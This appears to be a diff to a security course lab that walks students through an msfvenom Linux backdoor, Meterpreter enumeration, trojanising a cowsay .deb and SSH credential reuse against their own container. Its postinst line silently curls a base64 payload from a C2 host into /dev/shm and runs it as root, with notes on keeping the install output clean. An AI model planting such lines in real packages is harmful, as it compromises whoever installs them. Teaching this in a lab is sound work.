@@ -5,6 +5,8 @@
 Download this zip file onto your Linux VM 
 https://github.com/EasyTier/EasyTier/releases/download/v2.7.0/easytier-linux-x86_64-v2.7.0.zip
 
+You already built a backdoor application against Windows. Linux works the same way. The payload generator is still msfvenom, and the command changes in one place: the format flag is -f elf instead of -f exe. ELF is the native executable format on Linux, the way PE is on Windows.
+
 Unzip: 
 ```
 cd ~/Downloads
@@ -89,7 +91,7 @@ exploit -j
 
 ## Command Cross Over 
 
-Enter your Meterpreter 
+Linux Meterpreter and Windows Meterpreter share a name and not much else. Some commands behave identically, some produce different output, and some do not exist. Finding out which commands cross over is the point of this task. Take the six Meterpreter enumeration commands you used on Windows, run each one against your Linux session, and record what happens.
 ```
 sessions -i 1
 ```
@@ -104,6 +106,12 @@ sessions -i 1
 |-|-|-|
 
 # Backdoor a .deb Package 
+
+## Why this is a good cover 
+
+Debian packages can carry maintainer scripts that dpkg runs at install time. The postinst script runs after the package files are unpacked, and dpkg -i runs it as root. A modified package therefore executes whatever you place in that script with full privileges on the machine where it is installed. Attackers hide inside legitimate software for exactly this reason. You will take a real application package, add a payload line to its postinst script, and install it on your own container.
+
+Any .deb will do. This walkthrough uses Wave Terminal, waveterm-linux-amd64-0.14.5.deb, because it was the first .deb I found on my workstation while building the lab.
 
 ### First thing we need to do is encode our backdoor as base64
 
@@ -130,11 +138,17 @@ run -j
 apt download cowsay && ls -l *.deb
 ```
 ### Now we can unpack our .deb file 
+
+dpkg-deb -R extracts a package into a plain directory tree with two parts. The DEBIAN/ directory holds the control files and maintainer scripts. Everything else (usr/, opt/, and so on) is the filesystem payload that installs onto the machine.
+
 ```
 dpkg-deb -R cowsay_3.03+dfsg2-8_all.deb cowsay_mod
 ls -l cowsay_mod/DEBIAN/
 ```
 Then create a postinst file and modify it
+
+Append your payload line at the end of the file. The script runs as root during installation, so the line inherits root. It also has to stay silent while it runs. The next section gives you the exact line and explains why each piece is shaped the way it is.
+
 ```
 cd ~/cowsay_mod/DEBIAN
 [ -f postinst ] || printf '#!/bin/sh\n' > postinst
@@ -142,6 +156,13 @@ echo 'curl --silent http://192.168.77.60:8000/y.b 2>/dev/null | base64 -d > /dev
 chmod 0755 postinst
 cat postinst
 ```
+- Each piece does one job 
+  - `curl --silent http://192.168.77.60:4000/y.b` pulls the base64-encoded payload from your staging server. 192.168.77.60 is your C2 host (your Kali VM), and the 2>/dev/null drops curl's errors.
+  - `base64 -d > /dev/shm/runrun` decodes the stream straight into a file. The base64 wrapper keeps a raw binary from ever sitting in a staging directory, and its own errors are dropped too.
+  - `/dev/shm` is a tmpfs filesystem. Files there live in memory and vanish on reboot.
+  - `chmod +x /dev/shm/runrun` makes the dropped file executable.
+  - `>/dev/null 2>&1` hides everything the payload prints. Order matters here: point stdout at /dev/null first, then send stderr to wherever stdout goes. The other way around leaves stderr attached to the terminal.
+  - The trailing & backgrounds the entire command chain, so postinst finishes right away while the payload runs quietly behind the installer.
 
 ### Now start a python server on champuser@kali 
 ```
@@ -154,6 +175,10 @@ curl -s http://192.168.77.60:8000/y.b | wc -c
 ```
 
 ### if it works we can then build backup and run our .deb
+
+dpkg-deb -b packs the modified directory tree back into a .deb. The result carries your postinst changes and looks like the original package to anyone who installs it.
+
+Install with dpkg -i. The postinst script runs as root, the payload line executes in the background, and the installer output stays clean. Your job is to confirm the session comes back to your C2 handler.
 ```
 cd ~
 mv cowsay_3.03+dfsg2-8_all.deb cowsay_3.03+dfsg2-8_all.deb.bk
@@ -164,6 +189,7 @@ ls -l cowsay_3.03+dfsg2-8_all.deb*
 
 sudo dpkg -i cowsay_3.03+dfsg2-8_all.deb
 ```
+If nothing comes back, check the silent line first. A wrong URL or port fails quietly by design, so run the curl part by hand from the container before you blame the handler.
 
 [Video](https://drive.google.com/file/d/1TQ8Fxi6DrlDYrysXZf5xpr85WQp_bZ62/view?usp=sharing)
 
@@ -176,6 +202,12 @@ sudo rm /dev/shm/runrun
 ---
 
 # Stolen Credentials: ssh_login
+
+Password reuse is one of the quietest ways into a network. People repeat passwords across accounts and machines, so a credential from one place often opens another. Attackers sweep harvested logins across every SSH port they can find and keep whatever sticks. This task plays that role against your own container, using the course account and password you already have.
+
+The tooling is your choice. Metasploit has a built-in module for this job: auxiliary/scanner/ssh/ssh_login, which takes a host, a port, and a set of credentials and tries SSH logins for you. Any SSH client or script does the same work. Metasploit simply carries modules that expedite many of the manual tasks you would run by hand.
+
+Every Metasploit module ships with its own settings, and each one demands different values. Run show options as soon as a module is loaded. It lists what is required, what is optional, and which defaults are in play. Most failed module runs trace back to a setting nobody filled in.
 
 ```
 use auxiliary/scanner/ssh/ssh_login
@@ -203,7 +235,10 @@ sessions
 |Payload removed | /dev/shm/runrun deleted|
 |No strays | ps aux shows no payload processes|
 
-Teardown 
+## Teardown 
+
+Take down what you built. Remove the payload file, close your sessions, and stop any handler still listening. If the backdoored package is still installed on your container, remove it or reinstall the clean copy from the .deb.bk backup. Then check ps for anything you left running.
+
 ```
 # ws-21
 sudo rm -f /dev/shm/runrun
